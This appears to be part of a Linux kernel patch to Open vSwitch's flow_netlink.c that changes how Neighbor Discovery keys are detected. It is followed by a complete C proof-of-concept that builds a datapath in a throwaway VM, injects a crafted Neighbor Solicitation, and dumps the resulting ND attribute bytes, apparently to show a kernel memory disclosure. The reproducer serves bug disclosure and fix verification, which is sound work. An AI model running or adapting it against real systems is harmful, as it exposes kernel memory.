- 1 file changed, 1 insertion(+), 2 deletions(-)
-
-diff --git a/net/openvswitch/flow_netlink.c b/net/openvswitch/flow_netlink.c
-index de0053f..783dbe4 100644
---- a/net/openvswitch/flow_netlink.c
-+++ b/net/openvswitch/flow_netlink.c
-@@ -2207,8 +2207,7 @@ static int __ovs_nla_put_key(const struct sw_flow_key *swkey,
- 			icmpv6_key->icmpv6_type = ntohs(output->tp.src);
- 			icmpv6_key->icmpv6_code = ntohs(output->tp.dst);
- 
--			if (swkey->tp.src == htons(NDISC_NEIGHBOUR_SOLICITATION) ||
--			    swkey->tp.src == htons(NDISC_NEIGHBOUR_ADVERTISEMENT)) {
-+			if (sw_flow_key_is_nd(swkey)) {
- 				struct ovs_key_nd *nd_key;
- 
- 				nla = nla_reserve(skb, OVS_KEY_ATTR_ND, sizeof(*nd_key));
-base-commit: 9e74372f2d5d53703018ea93805f0f3315399193
--- 
-2.51.0
-
-Reproducer (poc.c, complete and not part of the commit):
-
-/*
- * Open vSwitch neighbor-discovery upcall reproducer.
- *
- * Runs as the static init process of a disposable QEMU guest.  It creates an
- * empty Open vSwitch datapath and an internal vport, injects one IPv6 Neighbor
- * Solicitation whose ICMPv6 code is nonzero, and decodes the resulting miss
- * upcall.  The decoded OVS_KEY_ATTR_ND payload is printed byte for byte.
- */
-#define _GNU_SOURCE
-#include <arpa/inet.h>
-#include <errno.h>
-#include <fcntl.h>
-#include <linux/genetlink.h>
-#include <linux/if.h>
-#include <linux/if_ether.h>
-#include <linux/if_packet.h>
-#include <linux/netlink.h>
-#include <linux/openvswitch.h>
-#include <poll.h>
-#include <stdarg.h>
-#include <stdint.h>
-#include <stdio.h>
-#include <string.h>
-#include <sys/ioctl.h>
-#include <sys/mount.h>
-#include <sys/reboot.h>
-#include <sys/socket.h>
-#include <sys/stat.h>
-#include <sys/types.h>
-#include <time.h>
-#include <unistd.h>
-
-#ifndef NLA_ALIGNTO
-#define NLA_ALIGNTO 4
-#endif
-#ifndef NLA_ALIGN
-#define NLA_ALIGN(length) (((length) + NLA_ALIGNTO - 1) & ~(NLA_ALIGNTO - 1))
-#endif
-#ifndef NLA_HDRLEN
-#define NLA_HDRLEN ((int)NLA_ALIGN(sizeof(struct nlattr)))
-#endif
-#ifndef NLA_TYPE_MASK
-#define NLA_TYPE_MASK 0x3fff
-#endif
-
-#define DATAPATH_NAME "ovsprobe0"
-#define VPORT_NAME "probe0"
-#define ND_PAYLOAD_LEN 28
-
-static void say(const char *format, ...)
-{
-	char buffer[2048];
-	va_list args;
-	int length;
-
-	va_start(args, format);
-	length = vsnprintf(buffer, sizeof(buffer), format, args);
-	va_end(args);
-	if (length < 0)
-		return;
-	if ((size_t)length >= sizeof(buffer))
-		length = sizeof(buffer) - 1;
-	(void)write(STDOUT_FILENO, buffer, (size_t)length);
-}
-
-static void mount_filesystem(const char *source, const char *target,
-			     const char *type)
-{
-	int result;
-
-	(void)mkdir(target, 0755);
-	errno = 0;
-	result = mount(source, target, type, 0, NULL);
-	say("POC_MOUNT type=%s rc=%d errno=%d\n",
-	    type, result, result < 0 ? errno : 0);
-}
-
-static uint32_t next_sequence = 1;
-
-static int netlink_send(int fd, struct nlmsghdr *nlh)
-{
-	struct sockaddr_nl kernel = { .nl_family = AF_NETLINK };
-	ssize_t result;
-
-	nlh->nlmsg_seq = next_sequence++;
-	nlh->nlmsg_pid = 0;
-	result = sendto(fd, nlh, nlh->nlmsg_len, 0,
-			(struct sockaddr *)&kernel, sizeof(kernel));
-	if (result < 0)
-		return -errno;
-	if ((size_t)result != nlh->nlmsg_len)
-		return -EIO;
-	return 0;
-}
-
-static int add_attr(struct nlmsghdr *nlh, size_t capacity, uint16_t type,
-		    const void *data, size_t data_len)
-{
-	size_t offset = NLMSG_ALIGN(nlh->nlmsg_len);
-	size_t length = NLA_HDRLEN + data_len;
-	size_t padded = NLA_ALIGN(length);
-	struct nlattr *attribute;
-
-	if (offset + padded > capacity)
-		return -ENOSPC;
-	attribute = (struct nlattr *)((char *)nlh + offset);
-	attribute->nla_type = type;
-	attribute->nla_len = (uint16_t)length;
-	memcpy((char *)attribute + NLA_HDRLEN, data, data_len);
-	if (padded > length)
-		memset((char *)attribute + length, 0, padded - length);
-	nlh->nlmsg_len = (uint32_t)(offset + padded);
-	return 0;
-}
-
-static void init_ovs_message(struct nlmsghdr *nlh, size_t capacity,
-			     uint16_t family, uint16_t flags, uint8_t command,
-			     uint8_t version, int dp_ifindex)
-{
-	struct genlmsghdr *genl;
-	struct ovs_header *header;
-
-	memset(nlh, 0, capacity);
-	nlh->nlmsg_len = NLMSG_LENGTH(GENL_HDRLEN + sizeof(struct ovs_header));
-	nlh->nlmsg_type = family;
-	nlh->nlmsg_flags = flags;
-	genl = (struct genlmsghdr *)NLMSG_DATA(nlh);
-	genl->cmd = command;
-	genl->version = version;
-	header = (struct ovs_header *)((char *)genl + GENL_HDRLEN);
-	header->dp_ifindex = dp_ifindex;
-}
-
-static int receive_ack(int fd, uint32_t sequence)
-{
-	char buffer[16384];
-
-	for (;;) {
-		ssize_t length = recv(fd, buffer, sizeof(buffer), 0);
-		struct nlmsghdr *nlh;
-		int remaining;
-
-		if (length < 0) {
-			if (errno == EINTR)
-				continue;
-			return -errno;
-		}
-		remaining = (int)length;
-		for (nlh = (struct nlmsghdr *)buffer; NLMSG_OK(nlh, remaining);
-		     nlh = NLMSG_NEXT(nlh, remaining)) {
-			if (nlh->nlmsg_seq != sequence)
-				continue;
-			if (nlh->nlmsg_type == NLMSG_ERROR) {
-				struct nlmsgerr *error = NLMSG_DATA(nlh);
-
-				return error->error;
-			}
-		}
-	}
-}
-
-static int resolve_family(int fd, const char *name, uint16_t *family_id)
-{
-	char request[512];
-	char response[16384];
-	struct nlmsghdr *nlh = (struct nlmsghdr *)request;
-	struct genlmsghdr *genl;
-	uint32_t sequence;
-	int result;
-
-	memset(request, 0, sizeof(request));
-	nlh->nlmsg_len = NLMSG_LENGTH(GENL_HDRLEN);
-	nlh->nlmsg_type = GENL_ID_CTRL;
-	nlh->nlmsg_flags = NLM_F_REQUEST;
-	genl = (struct genlmsghdr *)NLMSG_DATA(nlh);
-	genl->cmd = CTRL_CMD_GETFAMILY;
-	genl->version = 1;
-	result = add_attr(nlh, sizeof(request), CTRL_ATTR_FAMILY_NAME,
-			  name, strlen(name) + 1);
-	if (result < 0)
-		return result;
-	result = netlink_send(fd, nlh);
-	if (result < 0)
-		return result;
-	sequence = nlh->nlmsg_seq;
-
-	for (;;) {
-		ssize_t length = recv(fd, response, sizeof(response), 0);
-		struct nlmsghdr *reply;
-		int remaining;
-
-		if (length < 0) {
-			if (errno == EINTR)
-				continue;
-			return -errno;
-		}
-		remaining = (int)length;
-		for (reply = (struct nlmsghdr *)response;
-		     NLMSG_OK(reply, remaining);
-		     reply = NLMSG_NEXT(reply, remaining)) {
-			struct genlmsghdr *reply_genl;
-			struct nlattr *attribute;
-			int attributes_len;
-
-			if (reply->nlmsg_seq != sequence)
-				continue;
-			if (reply->nlmsg_type == NLMSG_ERROR) {
-				struct nlmsgerr *error = NLMSG_DATA(reply);
-
-				return error->error ? error->error : -ENOENT;
-			}
-			reply_genl = (struct genlmsghdr *)NLMSG_DATA(reply);
-			attributes_len = reply->nlmsg_len - NLMSG_HDRLEN -
-					 GENL_HDRLEN;
-			attribute = (struct nlattr *)((char *)reply_genl +
-						     GENL_HDRLEN);
-			for (; attributes_len >= (int)sizeof(*attribute) &&
-			       attribute->nla_len >= NLA_HDRLEN &&
-			       attribute->nla_len <= attributes_len;
-			     attributes_len -= NLA_ALIGN(attribute->nla_len),
-			     attribute = (struct nlattr *)((char *)attribute +
-							   NLA_ALIGN(attribute->nla_len))) {
-				if ((attribute->nla_type & NLA_TYPE_MASK) ==
-				    CTRL_ATTR_FAMILY_ID &&
-				    attribute->nla_len >= NLA_HDRLEN + sizeof(uint16_t)) {
-					memcpy(family_id,
-					       (char *)attribute + NLA_HDRLEN,
-					       sizeof(*family_id));
-					return 0;
-				}
-			}
-			return -ENOENT;
-		}
-	}
-}
-
-static int create_datapath(int fd, uint16_t family, uint32_t upcall_port)
-{
-	char request[512];
-	struct nlmsghdr *nlh = (struct nlmsghdr *)request;
-	uint32_t features = 0;
-	int result;
-
-	init_ovs_message(nlh, sizeof(request), family,
-			 NLM_F_REQUEST | NLM_F_ACK, OVS_DP_CMD_NEW,
-			 OVS_DATAPATH_VERSION, 0);
-	result = add_attr(nlh, sizeof(request), OVS_DP_ATTR_NAME,
-			  DATAPATH_NAME, strlen(DATAPATH_NAME) + 1);
-	if (!result)
-		result = add_attr(nlh, sizeof(request), OVS_DP_ATTR_UPCALL_PID,
-				  &upcall_port, sizeof(upcall_port));
-	if (!result)
-		result = add_attr(nlh, sizeof(request),
-				  OVS_DP_ATTR_USER_FEATURES,
-				  &features, sizeof(features));
-	if (result)
-		return result;
-	result = netlink_send(fd, nlh);
-	if (result)
-		return result;
-	return receive_ack(fd, nlh->nlmsg_seq);
-}
-
-static int create_vport(int fd, uint16_t family, int dp_ifindex,
-			uint32_t upcall_port)
-{
-	char request[512];
-	struct nlmsghdr *nlh = (struct nlmsghdr *)request;
-	uint32_t type = OVS_VPORT_TYPE_INTERNAL;
-	int result;
-
-	init_ovs_message(nlh, sizeof(request), family,
-			 NLM_F_REQUEST | NLM_F_ACK, OVS_VPORT_CMD_NEW,
-			 OVS_VPORT_VERSION, dp_ifindex);
-	result = add_attr(nlh, sizeof(request), OVS_VPORT_ATTR_NAME,
-			  VPORT_NAME, strlen(VPORT_NAME) + 1);
-	if (!result)
-		result = add_attr(nlh, sizeof(request), OVS_VPORT_ATTR_TYPE,
-				  &type, sizeof(type));
-	if (!result)
-		result = add_attr(nlh, sizeof(request),
-				  OVS_VPORT_ATTR_UPCALL_PID,
-				  &upcall_port, sizeof(upcall_port));
-	if (result)
-		return result;
-	result = netlink_send(fd, nlh);
-	if (result)
-		return result;
-	return receive_ack(fd, nlh->nlmsg_seq);
-}
-
-static int interface_index(const char *name)
-{
-	struct ifreq ifr;
-	int fd;
-
-	fd = socket(AF_INET, SOCK_DGRAM | SOCK_CLOEXEC, 0);
-	if (fd < 0)
-		return -errno;
-	memset(&ifr, 0, sizeof(ifr));
-	strncpy(ifr.ifr_name, name, IFNAMSIZ - 1);
-	if (ioctl(fd, SIOCGIFINDEX, &ifr) < 0) {
-		int saved = errno;
-
-		close(fd);
-		return -saved;
-	}
-	close(fd);
-	return ifr.ifr_ifindex;
-}
-
-static int interface_up(const char *name)
-{
-	struct ifreq ifr;
-	int fd;
-	int result;
-
-	fd = socket(AF_INET, SOCK_DGRAM | SOCK_CLOEXEC, 0);
-	if (fd < 0)
-		return -errno;
-	memset(&ifr, 0, sizeof(ifr));
-	strncpy(ifr.ifr_name, name, IFNAMSIZ - 1);
-	result = ioctl(fd, SIOCGIFFLAGS, &ifr);
-	if (!result) {
-		ifr.ifr_flags |= IFF_UP;
-		result = ioctl(fd, SIOCSIFFLAGS, &ifr);
-	}
-	result = result < 0 ? -errno : 0;
-	close(fd);
-	return result;
-}
-
-static uint32_t checksum_partial(const unsigned char *data, size_t length)
-{
-	uint32_t sum = 0;
-	size_t index;
-
-	for (index = 0; index + 1 < length; index += 2)
-		sum += ((uint32_t)data[index] << 8) | data[index + 1];
-	if (length & 1)
-		sum += (uint32_t)data[length - 1] << 8;
-	return sum;
-}
-
-static size_t build_neighbor_solicitation(unsigned char *frame,
-					  size_t capacity)
-{
-	const unsigned char destination_mac[6] =
-		{ 0x02, 0x00, 0x00, 0x00, 0x00, 0x02 };
-	const unsigned char source_mac[6] =
-		{ 0x02, 0x00, 0x00, 0x00, 0x00, 0x01 };
-	const size_t ethernet_length = 14;
-	const size_t ipv6_length = 40;
-	const size_t icmp_length = 24;
-	const size_t total = ethernet_length + ipv6_length + icmp_length;
-	unsigned char *ipv6 = frame + ethernet_length;
-	unsigned char *icmp = ipv6 + ipv6_length;
-	struct in6_addr source_address;
-	struct in6_addr target_address;
-	uint32_t version_flow;
-	uint16_t payload_length;
-	uint32_t checksum;
-	size_t index;
-
-	if (total > capacity)
-		return 0;
-	memset(frame, 0, total);
-	memcpy(frame, destination_mac, 6);
-	memcpy(frame + 6, source_mac, 6);
-	frame[12] = 0x86;
-	frame[13] = 0xdd;
-
-	version_flow = htonl(0x60000000U);
-	payload_length = htons((uint16_t)icmp_length);
-	memcpy(ipv6, &version_flow, 4);
-	memcpy(ipv6 + 4, &payload_length, 2);
-	ipv6[6] = 58;  /* NEXTHDR_ICMP */
-	ipv6[7] = 255;
-	(void)inet_pton(AF_INET6, "fd00::1", &source_address);
-	(void)inet_pton(AF_INET6, "fd00::2", &target_address);
-	memcpy(ipv6 + 8, &source_address, 16);
-	memcpy(ipv6 + 24, &target_address, 16);
-
-	icmp[0] = 135; /* NDISC_NEIGHBOUR_SOLICITATION */
-	icmp[1] = 1;   /* Deliberately nonzero code, outside initialized case. */
-	memcpy(icmp + 8, &target_address, 16);
-
-	checksum = checksum_partial((unsigned char *)&source_address, 16) +
-		   checksum_partial((unsigned char *)&target_address, 16) +
-		   (uint32_t)(icmp_length >> 16) +
-		   (uint32_t)(icmp_length & 0xffff) + 58;
-	checksum += checksum_partial(icmp, icmp_length);
-	while (checksum >> 16)
-		checksum = (checksum & 0xffff) + (checksum >> 16);
-	checksum = ~checksum & 0xffff;
-	icmp[2] = (unsigned char)(checksum >> 8);
-	icmp[3] = (unsigned char)(checksum & 0xff);
-	for (index = 0; index < total; index++)
-		say("%02x", frame[index]);
-	say("\n");
-	return total;
-}
-
-static void print_hex(const unsigned char *data, size_t length)
-{
-	size_t index;
-
-	for (index = 0; index < length; index++)
-		say("%02x", data[index]);
-}
-
-static int inspect_upcall(int fd, uint16_t packet_family)
-{
-	unsigned char buffer[65536];
-	struct timespec start;
-
-	(void)clock_gettime(CLOCK_MONOTONIC, &start);
-	for (;;) {
-		struct timespec now;
-		struct pollfd descriptor = { .fd = fd, .events = POLLIN };
-		ssize_t length;
-		struct nlmsghdr *nlh;
-		int remaining;
-		int poll_result = poll(&descriptor, 1, 5000);
-
-		if (poll_result == 0) {
-			say("POC_UPCALL_TIMEOUT\n");
-			return -ETIMEDOUT;
-		}
-		if (poll_result < 0) {
-			if (errno == EINTR)
-				continue;
-			return -errno;
-		}
-		length = recv(fd, buffer, sizeof(buffer), 0);
-		if (length < 0)
-			return -errno;
-		(void)clock_gettime(CLOCK_MONOTONIC, &now);
-		say("POC_UPCALL_RECV bytes=%zd elapsed_ms=%lld\n",
-		    length,
-		    (long long)(now.tv_sec - start.tv_sec) * 1000 +
-		    (now.tv_nsec - start.tv_nsec) / 1000000);
-		remaining = (int)length;
-		for (nlh = (struct nlmsghdr *)buffer;
-		     NLMSG_OK(nlh, remaining);
-		     nlh = NLMSG_NEXT(nlh, remaining)) {
-			struct genlmsghdr *genl;
-			struct nlattr *attribute;
-			int attributes_len;
-			int saw_nd = 0;
-			int saw_target_packet = 0;
-
-			if (nlh->nlmsg_type != packet_family)
-				continue;
-			genl = (struct genlmsghdr *)NLMSG_DATA(nlh);
-			say("POC_UPCALL cmd=%u version=%u\n",
-			    genl->cmd, genl->version);
-			if (genl->cmd != OVS_PACKET_CMD_MISS)
-				continue;
-			attributes_len = nlh->nlmsg_len - NLMSG_HDRLEN -
-					 GENL_HDRLEN - sizeof(struct ovs_header);
-			attribute = (struct nlattr *)((char *)genl + GENL_HDRLEN +
-						     sizeof(struct ovs_header));
-			for (; attributes_len >= (int)sizeof(*attribute) &&
-			       attribute->nla_len >= NLA_HDRLEN &&
-			       attribute->nla_len <= attributes_len;
-			     attributes_len -= NLA_ALIGN(attribute->nla_len),
-			     attribute = (struct nlattr *)((char *)attribute +
-							   NLA_ALIGN(attribute->nla_len))) {
-				uint16_t type = attribute->nla_type & NLA_TYPE_MASK;
-
-				say("POC_PACKET_ATTR type=%u len=%u\n",
-				    type, attribute->nla_len);
-				if (type != OVS_PACKET_ATTR_KEY)
-					continue;
-				{
-					unsigned char *nested =
-						(unsigned char *)attribute + NLA_HDRLEN;
-					int nested_len = attribute->nla_len - NLA_HDRLEN;
-					struct nlattr *key_attr =
-						(struct nlattr *)nested;
-
-					for (; nested_len >= (int)sizeof(*key_attr) &&
-					       key_attr->nla_len >= NLA_HDRLEN &&
-					       key_attr->nla_len <= nested_len;
-					     nested_len -= NLA_ALIGN(key_attr->nla_len),
-					     key_attr = (struct nlattr *)((char *)key_attr +
-									   NLA_ALIGN(key_attr->nla_len))) {
-						uint16_t key_type =
-							key_attr->nla_type & NLA_TYPE_MASK;
-						size_t key_length =
-							key_attr->nla_len - NLA_HDRLEN;
-						unsigned char *key_data =
-							(unsigned char *)key_attr + NLA_HDRLEN;
-
-						say("POC_KEY_ATTR type=%u len=%zu\n",
-						    key_type, key_length);
-						if (key_type == OVS_KEY_ATTR_ND) {
-							size_t index;
-							int nonzero = 0;
-
-							say("POC_ND_ATTR len=%zu hex=",
-							    key_length);
-							print_hex(key_data, key_length);
-							say("\n");
-							for (index = 0; index < key_length; index++)
-								if (key_data[index])
-									nonzero++;
-							say("POC_ND_NONZERO=%d\n", nonzero);
-							saw_nd = 1;
-						} else if (key_type == OVS_KEY_ATTR_ICMPV6 &&
-							   key_length >= 2) {
-							say("POC_ICMPV6 type=%u code=%u\n",
-							    key_data[0], key_data[1]);
-							if (key_data[0] == 135 && key_data[1] == 1)
-								saw_target_packet = 1;
-						} else if (key_type == OVS_KEY_ATTR_IN_PORT &&
-							   key_length >= 4) {
-							uint32_t in_port;
-
-							memcpy(&in_port, key_data, 4);
-							say("POC_IN_PORT=%u\n", in_port);
-						}
-					}
-				}
-			}
-			if (!saw_target_packet) {
-				say("POC_UPCALL_SKIP unrelated_packet=1\n");
-				continue;
-			}
-			if (saw_nd)
-				say("POC_RESULT=ND_ATTR_PRESENT\n");
-			else
-				say("POC_RESULT=ND_ATTR_ABSENT\n");
-			return saw_nd ? 1 : 0;
-		}
-	}
-}
-
-static void power_off(void)
-{
-	sync();
-	(void)reboot(RB_POWER_OFF);
-	for (;;)
-		pause();
-}
-
-int main(void)
-{
-	struct sockaddr_nl local = { .nl_family = AF_NETLINK };
-	socklen_t local_length = sizeof(local);
-	unsigned char frame[256];
-	struct sockaddr_ll packet_address;
-	uint16_t datapath_family, vport_family, packet_family;
-	uint32_t upcall_port;
-	size_t frame_length;
-	int netlink_fd, packet_fd, packet_index;
-	int dp_index, result;
-	ssize_t sent;
-	int sysctl_fd;
-
-	setvbuf(stdout, NULL, _IONBF, 0);
-	say("POC_BEGIN reproducer=ovs-nd-upcall\n");
-	mount_filesystem("proc", "/proc", "proc");
-	mount_filesystem("sysfs", "/sys", "sysfs");
-	sysctl_fd = open("/proc/sys/net/ipv6/conf/all/disable_ipv6",
-			 O_WRONLY | O_CLOEXEC);
-	if (sysctl_fd >= 0) {
-		sent = write(sysctl_fd, "1\n", 2);
-		say("POC_DISABLE_AUTO_IPV6 rc=%zd errno=%d\n",
-		    sent, sent < 0 ? errno : 0);
-		close(sysctl_fd);
-	} else {
-		say("POC_DISABLE_AUTO_IPV6 open_errno=%d\n", errno);
-	}
-
-	netlink_fd = socket(AF_NETLINK, SOCK_RAW | SOCK_CLOEXEC, NETLINK_GENERIC);
-	if (netlink_fd < 0) {
-		say("POC_SOCKET_FAILED errno=%d\n", errno);
-		goto out;
-	}
-	if (bind(netlink_fd, (struct sockaddr *)&local, sizeof(local)) < 0) {
-		say("POC_BIND_FAILED errno=%d\n", errno);
-		goto out;
-	}
-	if (getsockname(netlink_fd, (struct sockaddr *)&local, &local_length) < 0) {
-		say("POC_GETSOCKNAME_FAILED errno=%d\n", errno);
-		goto out;
-	}
-	upcall_port = local.nl_pid;
-	say("POC_NETLINK_PORT=%u\n", upcall_port);
-
-	result = resolve_family(netlink_fd, OVS_DATAPATH_FAMILY, &datapath_family);
-	say("POC_RESOLVE name=%s rc=%d id=%u\n", OVS_DATAPATH_FAMILY,
-	    result, result ? 0 : datapath_family);
-	if (result)
-		goto out;
-	result = resolve_family(netlink_fd, OVS_VPORT_FAMILY, &vport_family);
-	say("POC_RESOLVE name=%s rc=%d id=%u\n", OVS_VPORT_FAMILY,
-	    result, result ? 0 : vport_family);
-	if (result)
-		goto out;
-	result = resolve_family(netlink_fd, OVS_PACKET_FAMILY, &packet_family);
-	say("POC_RESOLVE name=%s rc=%d id=%u\n", OVS_PACKET_FAMILY,
-	    result, result ? 0 : packet_family);
-	if (result)
-		goto out;
-
-	result = create_datapath(netlink_fd, datapath_family, upcall_port);
-	say("POC_DATAPATH_NEW rc=%d errno=%d\n",
-	    result, result ? -result : 0);
-	if (result)
-		goto out;
-	dp_index = interface_index(DATAPATH_NAME);
-	say("POC_DATAPATH_IFINDEX=%d\n", dp_index);
-	if (dp_index < 0)
-		goto out;
-
-	result = create_vport(netlink_fd, vport_family, dp_index, upcall_port);
-	say("POC_VPORT_NEW rc=%d errno=%d\n",
-	    result, result ? -result : 0);
-	if (result)
-		goto out;
-	packet_index = interface_index(VPORT_NAME);
-	say("POC_VPORT_IFINDEX=%d\n", packet_index);
-	if (packet_index < 0)
-		goto out;
-	result = interface_up(VPORT_NAME);
-	say("POC_VPORT_UP rc=%d errno=%d\n", result, result ? -result : 0);
-	if (result)
-		goto out;
-
-	frame_length = build_neighbor_solicitation(frame, sizeof(frame));
-	if (!frame_length) {
-		say("POC_PACKET_BUILD_FAILED\n");
-		goto out;
-	}
-	packet_fd = socket(AF_PACKET, SOCK_RAW | SOCK_CLOEXEC, htons(ETH_P_ALL));
-	if (packet_fd < 0) {
-		say("POC_PACKET_SOCKET_FAILED errno=%d\n", errno);
-		goto out;
-	}
-	memset(&packet_address, 0, sizeof(packet_address));
-	packet_address.sll_family = AF_PACKET;
-	packet_address.sll_protocol = htons(ETH_P_IPV6);
-	packet_address.sll_ifindex = packet_index;
-	packet_address.sll_halen = ETH_ALEN;
-	memcpy(packet_address.sll_addr, frame, ETH_ALEN);
-	sent = sendto(packet_fd, frame, frame_length, 0,
-		      (struct sockaddr *)&packet_address, sizeof(packet_address));
-	say("POC_PACKET_SEND rc=%zd errno=%d\n", sent, sent < 0 ? errno : 0);
-	close(packet_fd);
-	if (sent < 0)
-		goto out;
-
-	result = inspect_upcall(netlink_fd, packet_family);
-	say("POC_DONE result=%d\n", result);
-out:
-	say("POC_END\n");
-	power_off();
-	return 0;
-}
